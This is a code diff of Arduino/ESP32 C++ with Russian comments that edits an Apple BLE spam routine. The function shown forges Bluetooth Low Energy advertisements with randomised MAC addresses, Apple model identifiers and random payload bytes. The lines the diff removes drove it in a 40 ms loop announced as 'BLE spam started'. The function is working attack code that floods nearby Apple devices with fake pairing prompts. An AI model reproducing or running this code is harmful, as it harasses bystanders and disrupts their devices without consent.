@@ -1,13 +1,3 @@
-#include <NimBLEDevice.h>
-
-NimBLEAdvertising* pAdv = nullptr;
-
-// Модели Apple из ble_spam.cpp
-const uint8_t APPLE_MODELS[][2] = {
-  {0x02,0xe6},{0x0a,0x20},{0x0e,0x20},{0x0a,0x07},{0x0c,0x0e},{0x07,0x2f},
-  {0x05,0x0a},{0x06,0x0d},{0x06,0x09},{0x05,0x09},{0x05,0x06},{0x03,0x02},
-};
-
 void advertiseApple() {
   // 1. Случайный MAC
   uint8_t addr[6];
@@ -30,22 +20,10 @@ void advertiseApple() {
   p[i++] = model[0]; p[i++] = model[1];
   p[i++] = 0x55;            // status
   while (i < 31) p[i++] = random(256);
-  data.addData(p, 31);
+  data.addData((const uint8_t*)p, 31);   // ← ИЗМЕНЁННАЯ СТРОКА
 
   // 3. Отправить
   pAdv->stop();
   pAdv->setAdvertisementData(data);
   pAdv->start();
-}
-
-void setup() {
-  Serial.begin(115200);
-  NimBLEDevice::init("");
-  pAdv = NimBLEDevice::getAdvertising();
-  Serial.println("BLE spam started");
-}
-
-void loop() {
-  advertiseApple();
-  delay(40); // пауза между пакетами
 }
